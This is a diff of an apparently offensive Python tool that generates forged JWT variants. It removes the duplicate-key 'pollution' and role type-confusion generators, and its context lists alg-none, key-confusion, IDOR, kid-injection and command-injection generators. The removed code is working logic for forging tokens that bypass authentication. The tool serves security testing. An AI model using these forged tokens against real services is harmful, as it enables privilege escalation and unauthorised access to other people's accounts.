@@ -57,7 +57,7 @@ def sign_hs(alg: str, signing_input: str, secret) -> str:
 
 
 def make_token(header: dict, payload, alg_secret=None, raw_payload: str = None) -> str:
-    """Build a token. payload=dict → json dump; raw_payload → verbatim JSON (for pollution)."""
+    """Build a token. payload=dict → json dump; raw_payload → verbatim JSON string."""
     h = b64e(json.dumps(header, separators=(",", ":")).encode())
     if raw_payload is not None:
         p = b64e(raw_payload.encode())
@@ -158,28 +158,6 @@ def v_confusion(token: str, pem: str):
                     "token": f"{si}.{sign_hs('HS256', si, der)}"})
     except Exception:
         pass
-    return out
-
-
-def v_pollution(token: str, claim="role", values=("user", "admin")):
-    """Duplicate JSON keys in payload — server libs disagree on first-vs-last."""
-    t = parse(token)
-    p = dict(t["payload"])
-    p.pop(claim, None)
-    base = json.dumps(p, separators=(",", ":")).rstrip("}")
-    dupes = ",".join(f'"{claim}":{json.dumps(v)}' for v in values)
-    raw = base + ("," if base != "{" else "") + dupes + "}"
-    out = [{"name": f"payload pollution ({claim}={'/'.join(map(str, values))})",
-            "category": "pollution", "token": make_token(dict(t["header"]), None, raw_payload=raw)}]
-    # header alg pollution: HS256 first, none last (and reverse)
-    h = dict(t["header"])
-    h.pop("alg", None)
-    hbase = json.dumps(h, separators=(",", ":")).rstrip("}")
-    for order in (("HS256", "none"), ("none", "HS256")):
-        hraw = f"{hbase},\"alg\":\"{order[0]}\",\"alg\":\"{order[1]}\"}}"
-        si = b64e(hraw.encode()) + "." + t["token"].split(".")[1]
-        out.append({"name": f"header alg pollution ({order[0]}→{order[1]})",
-                    "category": "pollution", "token": f"{si}."})
     return out
 
 
@@ -342,24 +320,6 @@ def v_idor_claims(token: str, secret=None):
                 suffix = " [orig sig — sign with cracked secret for real IDOR test]"
             out.append({"name": f"IDOR {k}→{lbl}{suffix}", "category": "idor",
                         "token": tok, "signed": signable})
-    return out
-
-
-def v_type_confusion(token: str, claim="role"):
-    t = parse(token)
-    out = []
-    cases = [
-        ("array", ["admin", "user"]), ("bool true", True), ("int 1", 1),
-        ("object", {"admin": True}), ("null", None),
-    ]
-    for lbl, val in cases:
-        p = dict(t["payload"])
-        if claim in p or claim == "role":
-            p[claim] = val
-            h64, _, sig = t["token"].split(".")
-            tok = f"{h64}.{b64e(json.dumps(p, separators=(',', ':')).encode())}.{sig}"
-            out.append({"name": f"type confusion {claim}={lbl}", "category": "type-confusion",
-                        "token": tok})
     return out
 
 
@@ -572,8 +532,7 @@ def analyze(token: str) -> list:
     return f
 
 
-def build_all_variants(token: str, pubkey_pem=None, jku_url=None, x5u_url=None,
-                       pollute_claim="role", pollute_values=("user", "admin"), secret=None):
+def build_all_variants(token: str, pubkey_pem=None, jku_url=None, x5u_url=None, secret=None):
     variants = []
     variants += v_alg_none(token)
     variants += v_unsigned_tamper(token)
@@ -582,8 +541,6 @@ def build_all_variants(token: str, pubkey_pem=None, jku_url=None, x5u_url=None,
     variants += v_time_claims(token, secret=secret)
     variants += v_idor_claims(token, secret=secret)
     variants += v_aud_iss(token, secret=secret)
-    variants += v_type_confusion(token, pollute_claim)
-    variants += v_pollution(token, pollute_claim, tuple(pollute_values))
     variants += v_kid_inject(token)
     variants += v_kid_cmd(token)
     variants += v_psychic(token)
